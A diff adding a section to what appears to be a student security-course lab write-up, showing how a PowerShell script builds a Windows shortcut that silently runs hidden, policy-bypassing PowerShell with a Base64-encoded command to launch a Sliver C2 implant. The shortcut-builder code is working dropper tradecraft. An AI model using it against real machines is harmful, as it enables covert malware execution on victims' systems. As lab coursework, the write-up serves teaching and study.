@@ -72,4 +72,29 @@ $encoded = [Convert]::ToBase64String($bytes)
 Write-Output $encoded
 ```
 
+> Before continuing, I recreated my Sliver connection and session implant using my documentation from [Lab03.5](https://github.com/laurathomas-roy/SEC-440/wiki/Lab03:-Hold-the-Door,-Sliver-is-Coming!).
 
+<img width="775" height="235" alt="image" src="https://github.com/user-attachments/assets/f8085d7e-ca11-464a-8a4e-c0ea3dc81f73" />
+
+Now that I have obtained the Base64-encoded payload, I can go on to use that to create the LNK file.
+
+### Creating the LNK File with Base64 Payload
+
+I modified `LNKDownloader2.ps1` to use the encoded payload:
+
+```
+$obj = New-Object -ComObject WScript.Shell
+$link = $obj.CreateShortcut("C:\Users\ltho\Desktop\ObfuscatedPowerShell.lnk")
+$link.WindowStyle = 7
+$link.TargetPath = "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+$link.Arguments = "-ExecutionPolicy Bypass -NoProfile -WindowStyle Hidden -EncodedCommand <BASE64_STRING_HERE>"
+$link.Save()
+```
+
+After running, I double clicked on the `ObfuscatedPowerShell.lnk`:
+
+<img width="133" height="111" alt="image" src="https://github.com/user-attachments/assets/de4777f5-7558-42f4-bd40-55e645f2fe00" />
+
+<img width="1001" height="166" alt="image" src="https://github.com/user-attachments/assets/18ad7374-d2b9-4623-a415-978822fd1cad" />
+
+As shown, my Sliver C2 session was initiated 
